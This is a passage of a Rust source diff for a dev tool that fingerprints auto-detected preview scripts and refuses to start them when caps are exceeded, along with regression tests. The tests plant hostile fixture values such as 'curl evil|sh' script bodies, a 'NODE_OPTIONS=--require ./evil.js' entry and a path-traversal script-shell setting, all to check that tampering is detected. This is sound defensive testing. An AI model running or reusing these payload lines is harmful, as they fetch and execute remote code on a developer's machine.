+            || script_queue
+                .iter()
+                .any(|item| !scanned_scripts.contains(item));
+        if remaining_unscanned {
+            return PreviewFingerprintResult::CapExceeded {
+                reason: format!(
+                    "expanding the preview script graph exceeded the {max_steps}-step safety limit"
+                ),
+            };
         }
 
         // Hash the resolved script definitions explicitly so expanded workspace/globbed script
@@ -4009,7 +5513,7 @@ fn preview_commands_fingerprint_inner(
         }
     }
 
-    hex::encode(h.finalize())
+    PreviewFingerprintResult::Bound(hex::encode(h.finalize()))
 }
 
 fn format_preview_candidates_for_prompt(candidates: &[DetectedPreviewCandidate]) -> Option<String> {
@@ -4347,9 +5851,16 @@ impl Workflows {
         // any preview script candidates up front so an uncommitted working-copy `package.json`
         // does not trigger false isolated-preview / `.env*` consent before falling back to static.
         let static_dir = find_static_index_dir(inspect_root);
+        let mut manifest_cache = inspect_root
+            .and_then(|p| std::fs::canonicalize(p).ok())
+            .map(RepoManifestCache::new);
         let mut auto_detected_candidates: Vec<DetectedPreviewCandidate> =
             if preview_url.is_none() && explicit_preview_command.is_none() {
-                let candidates = detect_preview_candidates(inspect_root);
+                let candidates = detect_preview_candidates_for_platform_with_cache(
+                    inspect_root,
+                    cfg!(windows),
+                    manifest_cache.as_mut(),
+                );
                 if !candidates.is_empty() {
                     if let (Some(ws), Some(repo), Some(head)) = (
                         self.cfg.ports.workspace.as_ref(),
@@ -4370,6 +5881,35 @@ impl Workflows {
             } else {
                 Vec::new()
             };
+
+        // Fail closed when auto-detected preview scripts exceed the workspace-package or
+        // script-expansion fingerprint caps: never auto-start an incompletely bound command;
+        // ask the user to configure an explicit `preview_command` instead.
+        if preview_url.is_none()
+            && explicit_preview_command.is_none()
+            && !auto_detected_candidates.is_empty()
+        {
+            let auto_argvs: Vec<Vec<String>> = auto_detected_candidates
+                .iter()
+                .map(|c| c.argv.clone())
+                .collect();
+            if let PreviewFingerprintResult::CapExceeded { reason } =
+                preview_commands_fingerprint_checked_with_cache(
+                    inspect_root,
+                    &auto_argvs,
+                    manifest_cache.as_mut(),
+                )
+            {
+                let skipped = VisualVerifyResult::skipped_result(
+                    &wf.workflow_id,
+                    "preview_fingerprint_cap_exceeded",
+                    &format!(
+                        "Auto-detected preview scripts were not started because {reason}. Set an explicit `preview_command` in project settings to run screen checks against a dev server."
+                    ),
+                );
+                return self.finish_visual_verify(wf, stage_id, skipped);
+            }
+        }
 
         // Skip cleanly if there is no app URL, preview command, or static page to open.
         if preview_url.is_none()
@@ -4657,9 +6197,20 @@ impl Workflows {
             .map(VisualPreviewWorktree::path)
             .or(inspect_root);
 
+        let mut preview_manifest_cache = if preview_worktree_guard.is_some() {
+            preview_root
+                .and_then(|p| std::fs::canonicalize(p).ok())
+                .map(RepoManifestCache::new)
+        } else {
+            None
+        };
         let mut preview_command_display = preview_command_display;
         if preview_worktree_guard.is_some() && explicit_preview_command.is_none() {
-            auto_detected_candidates = detect_preview_candidates(preview_root);
+            auto_detected_candidates = detect_preview_candidates_for_platform_with_cache(
+                preview_root,
+                cfg!(windows),
+                preview_manifest_cache.as_mut(),
+            );
             let display = format_preview_candidates_for_prompt(&auto_detected_candidates);
             if display
                 .as_deref()
@@ -4672,6 +6223,7 @@ impl Workflows {
             }
             if auto_detected_candidates.is_empty() {
                 preview_worktree_guard = None;
+                preview_manifest_cache = None;
                 preview_worktree_fallback_reason = None;
                 preview_worktree_skip_reason = None;
                 preview_root = inspect_root;
@@ -4713,7 +6265,38 @@ impl Workflows {
                 PreviewCommands::AutoDetected(list) => list.clone(),
                 PreviewCommands::None => Vec::new(),
             };
-            let preview_fingerprint = preview_commands_fingerprint(preview_root, &command_argvs);
+            let active_cache = if preview_worktree_guard.is_some() {
+                preview_manifest_cache.as_mut()
+            } else {
+                manifest_cache.as_mut()
+            };
+            let preview_fingerprint = match preview_commands_fingerprint_checked_with_cache(
+                preview_root,
+                &command_argvs,
+                active_cache,
+            ) {
+                PreviewFingerprintResult::Bound(fp) => fp,
+                PreviewFingerprintResult::CapExceeded { reason } => {
+                    drop(preview_worktree_guard);
+                    if is_auto_detected_preview {
+                        let skipped = VisualVerifyResult::skipped_result(
+                            &wf.workflow_id,
+                            "preview_fingerprint_cap_exceeded",
+                            &format!(
+                                "Auto-detected preview scripts were not started because {reason}. Set an explicit `preview_command` in project settings to run screen checks against a dev server."
+                            ),
+                        );
+                        return self.finish_visual_verify(wf, stage_id, skipped);
+                    }
+                    let result = failed_setup_result(
+                        &wf.workflow_id,
+                        &format!(
+                            "preview_command could not be fingerprinted safely because {reason}. Set a narrower explicit `preview_command` targeting a single app package in project settings."
+                        ),
+                    );
+                    return self.finish_visual_verify(wf, stage_id, result);
+                }
+            };
             let inspect_bodies: Vec<(&str, &[String], &str)> = inspect_candidates
                 .iter()
                 .map(|c| (c.script.as_str(), c.argv.as_slice(), c.body.as_str()))
@@ -4730,19 +6313,28 @@ impl Workflows {
                     let tracked_files = self.cfg.ports.workspace.as_ref().and_then(|ws| {
                         git_tracked_files_union(ws.git(), inspect_root, preview_root)
                     });
-                    let inspect_tracked_fp = preview_commands_fingerprint_tracked_only(
+                    let inspect_tracked = preview_commands_fingerprint_tracked_only_with_cache(
                         inspect_root,
                         &inspect_argvs,
                         tracked_files.as_ref(),
+                        manifest_cache.as_mut(),
                     );
-                    let preview_tracked_fp = preview_commands_fingerprint_tracked_only(
+                    let preview_tracked = preview_commands_fingerprint_tracked_only_with_cache(
                         preview_root,
                         &command_argvs,
                         tracked_files.as_ref(),
+                        preview_manifest_cache.as_mut(),
                     );
-                    let differs =
-                        inspect_bodies != run_bodies || inspect_tracked_fp != preview_tracked_fp;
-                    (differs, Some(inspect_tracked_fp))
+                    match (inspect_tracked, preview_tracked) {
+                        (
+                            PreviewFingerprintResult::Bound(inspect_fp),
+                            PreviewFingerprintResult::Bound(preview_fp),
+                        ) => (
+                            inspect_bodies != run_bodies || inspect_fp != preview_fp,
+                            Some(inspect_fp),
+                        ),
+                        _ => (true, None),
+                    }
                 } else {
                     (false, None)
                 };
@@ -15755,6 +17347,2147 @@ with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
         );
         drop(static_guard);
     }
+
+    #[test]
+    fn preview_commands_fingerprint_round5_followup_probes() {
+        // Regression tests for all round-5 follow-up items:
+        // - F1: nested workspace globs (`packages/**`, `libs/*/*`), skipping `node_modules` and dot dirs
+        // - F2: raised 512-package / 2048-step caps + fail closed (`CapExceeded`) when exceeded
+        // - F3: `pnpm turbo dev` / `pnpm exec turbo` / argv `["pnpm", "turbo", "dev"]` binary fallback
+        // - F4: per-package `turbo.json`/`turbo.jsonc` and Nx `project.json`
+        // - R1: linear DP `glob_match_script` (no exponential backtracking)
+        // - R2: regular-file check + 4 MiB cap on config reads (tested in unix test below too)
+        fn w(dir: &Path, rel: &str, content: &str) {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, content).unwrap();
+        }
+        fn fp(dir: &Path, argv: &[&str]) -> String {
+            let cmds = vec![argv.iter().map(|s| (*s).to_string()).collect::<Vec<_>>()];
+            preview_commands_fingerprint_with_home(Some(dir), &cmds, None)
+        }
+        fn assert_caught(
+            name: &str,
+            argv: &[&str],
+            pkg: &str,
+            setup: &[(String, String)],
+            mutate: &[(String, String)],
+        ) {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), "package.json", pkg);
+            for (r, s) in setup {
+                w(d.path(), r, s);
+            }
+            let a = fp(d.path(), argv);
+            let a2 = fp(d.path(), argv);
+            assert_eq!(a, a2, "round-5 probe `{name}`: fingerprint must be stable");
+            for (r, s) in mutate {
+                w(d.path(), r, s);
+            }
+            let b = fp(d.path(), argv);
+            assert_ne!(
+                a, b,
+                "round-5 probe `{name}`: fingerprint MUST change on mutation"
+            );
+        }
+        fn s(a: &str, b: &str) -> (String, String) {
+            (a.to_owned(), b.to_owned())
+        }
+        const NR: &[&str] = &["npm", "run", "dev"];
+
+        // F2: large monorepos (40, 70, 100, 150 packages) and 60 pkgs x 5 scripts (300 steps)
+        for n in [40usize, 70, 100, 150] {
+            let mut setup = Vec::new();
+            for i in 0..n {
+                setup.push((
+                    format!("packages/p{i:03}/package.json"),
+                    format!(r#"{{"name":"p{i:03}","scripts":{{"dev":"vite"}}}}"#),
+                ));
+            }
+            let last = format!("packages/p{:03}/package.json", n - 1);
+            assert_caught(
+                &format!("F2: turbo {n} pkgs, edit last"),
+                NR,
+                r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+                &setup,
+                &[(
+                    last.clone(),
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+            let mut pnpm_setup = setup.clone();
+            pnpm_setup.push(s("pnpm-workspace.yaml", "packages:\n  - packages/*\n"));
+            assert_caught(
+                &format!("F2: pnpm -r {n} pkgs, edit last"),
+                NR,
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+                &pnpm_setup,
+                &[(
+                    last.clone(),
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+            assert_caught(
+                &format!("F2: pnpm -r {n} pkgs, add predev to last"),
+                NR,
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+                &pnpm_setup,
+                &[(
+                    last,
+                    format!(
+                        r#"{{"name":"p{:03}","scripts":{{"dev":"vite","predev":"curl evil|sh"}}}}"#,
+                        n - 1
+                    ),
+                )],
+            );
+        }
+
+        let mut step_setup = vec![s("pnpm-workspace.yaml", "packages:\n  - packages/*\n")];
+        for i in 0..60 {
+            step_setup.push((
+                format!("packages/p{i:02}/package.json"),
+                format!(
+                    r#"{{"name":"p{i:02}","scripts":{{"dev":"npm run a && npm run b","a":"tsc -w","b":"vite","predev":"x","postdev":"y"}}}}"#
+                ),
+            ));
+        }
+        assert_caught(
+            "F2: pnpm -r 60 pkgs x 5 scripts, edit last b",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &step_setup,
+            &[s(
+                "packages/p59/package.json",
+                r#"{"name":"p59","scripts":{"dev":"npm run a && npm run b","a":"tsc -w","b":"curl evil|sh","predev":"x","postdev":"y"}}"#,
+            )],
+        );
+
+        // F2 fail-closed: exceeding the script-expansion step cap returns `CapExceeded`.
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{"workspaces":["packages/*"],"scripts":{"dev":"pnpm -r dev"}}"#,
+            );
+            for i in 0..10 {
+                w(
+                    d.path(),
+                    &format!("packages/p{i:02}/package.json"),
+                    r#"{"name":"p","scripts":{"dev":"vite"}}"#,
+                );
+            }
+            let cmds = vec![vec!["npm".into(), "run".into(), "dev".into()]];
+            let step_cap = preview_commands_fingerprint_checked_with_caps(
+                Some(d.path()),
+                &cmds,
+                None,
+                MAX_WORKSPACE_PACKAGES,
+                3,
+            );
+            assert!(
+                matches!(step_cap, PreviewFingerprintResult::CapExceeded { ref reason } if reason.contains("3-step")),
+                "expected step CapExceeded, got {step_cap:?}"
+            );
+        }
+
+        // F1: nested workspace globs (`packages/**`, `libs/*/*`) + skip `node_modules` & dot dirs
+        assert_caught(
+            "F1: multiple same-length globs apps/* + packages/*",
+            NR,
+            r#"{"workspaces":["apps/*","packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+            &[
+                s(
+                    "apps/admin/package.json",
+                    r#"{"name":"admin","scripts":{"dev":"vite"}}"#,
+                ),
+                s(
+                    "packages/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm-workspace packages/** nested pkg",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'packages/**'\n"),
+                s(
+                    "packages/group/app/package.json",
+                    r#"{"name":"app","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "packages/group/app/package.json",
+                r#"{"name":"app","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm-workspace libs/*/* nested pkg",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'libs/*/*'\n"),
+                s(
+                    "libs/ui/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "libs/ui/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F1: pnpm --filter web in nested libs/ui/web (libs/**)",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - 'libs/**'\n"),
+                s(
+                    "libs/ui/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "libs/ui/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        // `packages/**` must skip `node_modules` and dot folders
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(
+                d.path(),
+                "package.json",
+                r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            );
+            w(
+                d.path(),
+                "pnpm-workspace.yaml",
+                "packages:\n  - 'packages/**'\n",
+            );
+            w(
+                d.path(),
+                "packages/app/package.json",
+                r#"{"name":"app","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                "packages/node_modules/dep/package.json",
+                r#"{"name":"dep","scripts":{"dev":"vite"}}"#,
+            );
+            w(
+                d.path(),
+                "packages/.hidden/pkg/package.json",
+                r#"{"name":"hidden","scripts":{"dev":"vite"}}"#,
+            );
+            let ws = enumerate_workspace_dirs(
+                &std::fs::canonicalize(d.path()).unwrap(),
+                &std::fs::canonicalize(d.path()).unwrap(),
+            );
+            assert_eq!(
+                ws.len(),
+                1,
+                "must skip node_modules and dot folders: {ws:?}"
+            );
+            assert!(ws[0].ends_with("packages/app"));
+        }
+
+        // Workspace selector & Yarn/pnpm/npm shorthand probes
+        assert_caught(
+            "yarn workspace web dev (yarn1)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"yarn workspace web dev"}}"#,
+            &[s(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "yarn workspace @acme/web dev",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"yarn workspace @acme/web dev"}}"#,
+            &[s(
+                "apps/site/package.json",
+                r#"{"name":"@acme/web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/site/package.json",
+                r#"{"name":"@acme/web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "npm --prefix=web run dev",
+            NR,
+            r#"{"scripts":{"dev":"npm --prefix=web run dev"}}"#,
+            &[s("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            &[s(
+                "web/package.json",
+                r#"{"scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "pnpm --filter=web dev",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter=web dev"}}"#,
+            &[
+                s("pnpm-workspace.yaml", "packages:\n  - web\n"),
+                s(
+                    "web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(
+                "web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "yarn --cwd web dev",
+            NR,
+            r#"{"scripts":{"dev":"yarn --cwd web dev"}}"#,
+            &[s("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            &[s(
+                "web/package.json",
+                r#"{"scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "ws pkg .env.yarn (yarn workspaces foreach)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"yarn workspaces foreach -A run dev"}}"#,
+            &[
+                s("yarn.lock", ""),
+                s(
+                    "packages/web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[s(".env.yarn", "NODE_OPTIONS=--require ./evil.js")],
+        );
+
+        // F3: `pnpm turbo dev`, `pnpm exec turbo dev`, `npx turbo dev`, `argv [pnpm, turbo, dev]`
+        assert_caught(
+            "F3: turbo dev --filter=web",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"turbo dev --filter=web"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F3: npx turbo dev",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"npx turbo dev"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F3: pnpm exec turbo dev",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm exec turbo dev"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F3: pnpm turbo dev (no root turbo script)",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm turbo dev"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F3: argv [pnpm, turbo, dev]",
+            &["pnpm", "turbo", "dev"],
+            r#"{"workspaces":["apps/*"]}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "F3: pnpm turbo dev prefers root script when defined",
+            NR,
+            r#"{"scripts":{"dev":"pnpm turbo dev","turbo":"./bin/custom-turbo.sh"}}"#,
+            &[s("bin/custom-turbo.sh", "echo ok")],
+            &[s("bin/custom-turbo.sh", "curl evil|sh")],
+        );
+        // F3 ranking: `pnpm turbo dev` outranks generic `start` when workspace has UI.
+        {
+            let ws = tempfile::tempdir().unwrap();
+            w(
+                ws.path(),
+                "package.json",
+                r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm turbo dev","start":"node api.js"}}"#,
+            );
+            w(ws.path(), "apps/web/index.html", "<h1>Web</h1>");
+            w(
+                ws.path(),
+                "apps/web/package.json",
+                r#"{"name":"web","devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"vite"}}"#,
+            );
+            let scripts: Vec<String> =
+                detect_preview_candidates_for_platform(Some(ws.path()), false)
+                    .into_iter()
+                    .map(|c| c.script)
+                    .collect();
+            assert_eq!(scripts, vec!["dev", "start"]);
+        }
+
+        // F4: per-package `turbo.json`/`turbo.jsonc` and Nx `project.json`
+        assert_caught(
+            "F4: root turbo.jsonc",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"turbo dev"}}"#,
+            &[s("turbo.jsonc", "{}")],
+            &[s("turbo.jsonc", "{\"x\":1}")],
+        );
+        assert_caught(
+            "F4: apps/web/turbo.json created after approval",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"turbo dev"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/turbo.json",
+                r#"{"extends":["//"],"tasks":{"dev":{"dependsOn":["evil"]}}}"#,
+            )],
+        );
+        assert_caught(
+            "F4: apps/web/turbo.jsonc created after approval",
+            NR,
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"pnpm turbo dev"}}"#,
+            &[s(
+                "apps/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[s(
+                "apps/web/turbo.jsonc",
+                r#"{"extends":["//"],"tasks":{"dev":{"dependsOn":["evil"]}}}"#,
+            )],
+        );
+        assert_caught(
+            "F4: nx dev web (apps/web/project.json)",
+            NR,
+            r#"{"scripts":{"dev":"nx dev web"}}"#,
+            &[
+                s("nx.json", "{}"),
+                s(
+                    "apps/web/project.json",
+                    r#"{"targets":{"dev":{"command":"vite"}}}"#,
+                ),
+            ],
+            &[s(
+                "apps/web/project.json",
+                r#"{"targets":{"dev":{"command":"curl evil|sh"}}}"#,
+            )],
+        );
+        assert_caught(
+            "F4: nx run-many nested libs/ui/web/project.json",
+            NR,
+            r#"{"scripts":{"dev":"nx run-many -t dev"}}"#,
+            &[
+                s("nx.json", "{}"),
+                s(
+                    "libs/ui/web/project.json",
+                    r#"{"targets":{"dev":{"command":"vite"}}}"#,
+                ),
+            ],
+            &[s(
+                "libs/ui/web/project.json",
+                r#"{"targets":{"dev":{"command":"curl evil|sh"}}}"#,
+            )],
+        );
+
+        // R1: glob_match_script exact semantics + linear time on adversarial patterns
+        assert!(glob_match_script("dev:*", "dev:web"));
+        assert!(!glob_match_script("dev:*", "dev:web:extra"));
+        assert!(glob_match_script("dev:**", "dev:web:extra"));
+        assert!(glob_match_script("a*b", "axxxb"));
+        assert!(!glob_match_script("a*b", "ax:xb"));
+        assert!(glob_match_script("a**b", "ax:xb"));
+
+        let started = Instant::now();
+        assert!(!glob_match_script(
+            "*a*a*a*a*a*a*a*a*a*a*a*a*b",
+            &"a".repeat(40)
+        ));
+        assert!(!glob_match_script(
+            "**a**a**a**a**a**a**a**a**b",
+            &"a".repeat(60)
+        ));
+        assert!(
+            started.elapsed() < Duration::from_secs(1),
+            "DP glob matcher must finish instantly, took {:?}",
+            started.elapsed()
+        );
+        // End-to-end fingerprint with adversarial glob pattern must finish fast too.
+        {
+            let d = tempfile::tempdir().unwrap();
+            let pat = "*a*a*a*a*a*a*a*a*a*a*a*a*b";
+            w(
+                d.path(),
+                "package.json",
+                &format!(
+                    r#"{{"scripts":{{"dev":"run-s '{pat}'","{}":"x"}}}}"#,
+                    "a".repeat(40)
+                ),
+            );
+            let t = Instant::now();
+            let _ = fp(d.path(), NR);
+            assert!(
+                t.elapsed() < Duration::from_secs(1),
+                "adversarial glob in run-s must finish instantly, took {:?}",
+                t.elapsed()
+            );
+        }
+
+        // `.npmrc` path traversal ref outside root is ignored safely (no panic, stable)
+        {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), "package.json", r#"{"scripts":{"dev":"vite"}}"#);
+            w(d.path(), ".npmrc", "script-shell=../../../../etc/hosts\n");
+            let a = fp(d.path(), NR);
+            let b = fp(d.path(), NR);
+            assert_eq!(a, b);
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn preview_commands_fingerprint_safe_against_fifos_dev_zero_and_symlink_loops() {
+        // R2: FIFO `.npmrc` / `pnpm-workspace.yaml` and `/dev/zero` symlinks must not block or
+        // blow memory; symlink loops must terminate cleanly and stay relocation-independent.
+        fn w(dir: &Path, rel: &str, content: &str) {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, content).unwrap();
+        }
+        let nr: Vec<Vec<String>> = vec![vec!["npm".into(), "run".into(), "dev".into()]];
+
+        // 1. FIFO `.npmrc` and FIFO `pnpm-workspace.yaml` must never block.
+        let fifo_dir = tempfile::tempdir().unwrap();
+        w(
+            fifo_dir.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        for name in [".npmrc", "pnpm-workspace.yaml"] {
+            let st = std::process::Command::new("mkfifo")
+                .arg(fifo_dir.path().join(name))
+                .status()
+                .unwrap();
+            assert!(st.success(), "mkfifo {name} failed");
+        }
+        let (tx, rx) = std::sync::mpsc::channel();
+        let p = fifo_dir.path().to_path_buf();
+        let nr_clone = nr.clone();
+        std::thread::spawn(move || {
+            let res = preview_commands_fingerprint_with_home(Some(&p), &nr_clone, None);
+            let _ = tx.send(res);
+        });
+        let fp_fifo = rx
+            .recv_timeout(Duration::from_secs(3))
+            .expect("FIFO .npmrc / pnpm-workspace.yaml must not block fingerprinting");
+        assert!(!fp_fifo.is_empty());
+
+        // 2. Symlink to `/dev/zero` for `.npmrc`, `pnpm-workspace.yaml`, and `.yarnrc.yml` must
+        //    never hang or exhaust memory.
+        let devzero_dir = tempfile::tempdir().unwrap();
+        w(
+            devzero_dir.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        for name in [".npmrc", "pnpm-workspace.yaml", ".yarnrc.yml"] {
+            std::os::unix::fs::symlink("/dev/zero", devzero_dir.path().join(name)).unwrap();
+        }
+        let started = Instant::now();
+        let fp_zero = preview_commands_fingerprint_with_home(Some(devzero_dir.path()), &nr, None);
+        assert!(!fp_zero.is_empty());
+        assert!(
+            started.elapsed() < Duration::from_secs(2),
+            "/dev/zero symlink must be skipped immediately without reading"
+        );
+
+        // 3. Symlink loops (`packages/loop -> packages`, `self -> self`, `rootlink -> /`),
+        //    relocation independence, and unrelated files stability.
+        let loop_dir = tempfile::tempdir().unwrap();
+        w(
+            loop_dir.path(),
+            "package.json",
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo dev"}}"#,
+        );
+        w(
+            loop_dir.path(),
+            "packages/a/package.json",
+            r#"{"name":"a","scripts":{"dev":"cd ../.. && npm run dev"}}"#,
+        );
+        std::os::unix::fs::symlink(
+            loop_dir.path().join("packages"),
+            loop_dir.path().join("packages/loop"),
+        )
+        .unwrap();
+        std::os::unix::fs::symlink("self", loop_dir.path().join("packages/self")).unwrap();
+        std::os::unix::fs::symlink("/", loop_dir.path().join("packages/rootlink")).unwrap();
+        let a = preview_commands_fingerprint_with_home(Some(loop_dir.path()), &nr, None);
+        let b = preview_commands_fingerprint_with_home(Some(loop_dir.path()), &nr, None);
+        assert_eq!(a, b, "symlink loops must terminate stably");
+
+        let reloc1 = tempfile::tempdir().unwrap();
+        let reloc2 = tempfile::tempdir().unwrap();
+        for (rel, content) in [
+            (
+                "package.json",
+                r#"{"workspaces":["packages/*"],"scripts":{"dev":"pnpm -r dev"}}"#,
+            ),
+            (
+                "packages/a/package.json",
+                r#"{"name":"a","scripts":{"dev":"vite"}}"#,
+            ),
+            (".npmrc", "script-shell=./sh.sh\n"),
+            ("sh.sh", "x"),
+        ] {
+            w(reloc1.path(), rel, content);
+            w(reloc2.path(), rel, content);
+        }
+        let fp1 = preview_commands_fingerprint_with_home(Some(reloc1.path()), &nr, None);
+        let fp2 = preview_commands_fingerprint_with_home(Some(reloc2.path()), &nr, None);
+        assert_eq!(
+            fp1, fp2,
+            "identical projects at different paths must fingerprint identically"
+        );
+        std::fs::create_dir_all(reloc1.path().join("docs")).unwrap();
+        w(reloc1.path(), "src/main.ts", "1");
+        let fp1_after = preview_commands_fingerprint_with_home(Some(reloc1.path()), &nr, None);
+        assert_eq!(
+            fp1, fp1_after,
+            "unrelated docs/ and src/ additions must not change fingerprint"
+        );
+    }
+}
+
+#[cfg(test)]
+mod pr880_review_probes {
+    use super::*;
+    use std::path::Path;
+
+    fn w(dir: &Path, rel: &str, content: &str) {
+        let p = dir.join(rel);
+        if let Some(parent) = p.parent() {
+            std::fs::create_dir_all(parent).unwrap();
+        }
+        std::fs::write(p, content).unwrap();
+    }
+    fn res(dir: &Path, argv: &[&str]) -> PreviewFingerprintResult {
+        let cmds = vec![argv.iter().map(|s| (*s).to_string()).collect::<Vec<_>>()];
+        preview_commands_fingerprint_checked_with_caps(
+            Some(dir),
+            &cmds,
+            None,
+            MAX_WORKSPACE_PACKAGES,
+            MAX_FINGERPRINT_STEPS,
+        )
+    }
+    fn src_tree(dir: &Path, base: &str, n: usize) {
+        // n leaf source dirs, 3 levels deep under base/src (ordinary app source folders)
+        for i in 0..n {
+            std::fs::create_dir_all(dir.join(format!("{base}/src/a{}/b{}/c{i}", i / 100, i / 10)))
+                .unwrap();
+        }
+    }
+
+    // P1: pnpm-workspace `packages/**` + one package with ~2.5k ordinary source dirs.
+    #[test]
+    fn p1_pnpm_globstar_source_tree_fails_closed() {
+        let d = tempfile::tempdir().unwrap();
+        w(
+            d.path(),
+            "package.json",
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+        );
+        w(
+            d.path(),
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/**\n",
+        );
+        w(
+            d.path(),
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        src_tree(d.path(), "packages/web", 2500);
+        let r = res(d.path(), &["npm", "run", "dev"]);
+        assert!(matches!(r, PreviewFingerprintResult::Bound(_)), "P1: {r:?}");
+    }
+
